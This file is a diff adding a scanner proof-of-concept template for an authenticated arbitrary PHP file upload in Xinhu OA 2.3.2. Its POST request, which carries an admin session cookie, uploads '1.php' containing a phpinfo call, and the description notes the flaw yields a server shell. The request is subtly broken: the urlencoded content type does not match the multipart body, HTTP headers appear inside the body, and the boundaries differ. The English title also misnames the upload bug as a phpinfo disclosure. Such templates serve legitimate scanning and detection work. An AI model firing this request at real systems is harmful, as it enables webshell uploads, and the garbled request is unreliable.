@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2490
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /index.php?a=upfile&m=upload&d=public&maxsize=100&ajaxbool=true&rnd=769871
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      ---------------------------40605609116060410203660967062
+      Content-Length: 250
+      Origin: http://www.xinhu2.com
+      Connection: close
+      Referer:http://www.xinhu2.com/index.php?m=upload&d=public&callback=&upkey=20220513091317429617&showid=fileidview
+      Cookie:deviceid=1650359786139;xinhu_mo_adminid=ye0xhh0xte0lp0yy0xtj0xtb0xtv0yy0xxt0jt0xtb0ye0yx0yp0le03;xinhu_ca_adminuser=admin;xinhu_ca_rempass=0;PHPSESSID=hp2qfqngssh75ij0r8j8kg6f47
+      -----------------------------40605609116060410203660967062
+      Content-Disposition: form-data; name="file"; filename="1.php"
+      Content-Type: application/octet-stream
+
+      <?php phpinfo(); ?>
+
+      -----------------------------40605609116060410203660967062--
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 信呼OA qcloudCosAction.php 任意文件上传漏洞
+    Description: |-
+      信呼 OA =v2.3.2 版本在webmain\task\runt\qcloudCosAction.php云存储下调用了qcloudCosClassAction方法，导致文件上传漏洞。通过该漏洞，攻击者可突破上传限制，上传 php 文件获取服务器shell。 利用前提是已经获取了用户名/登陆口令。 参考链接： + https://github.com/rainrocka/xinhu
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: plain app="信呼协同办公系统"
+  en:
+    Name: OA phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/5068ea3e5b82e10c31271586ba9c2b6d
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
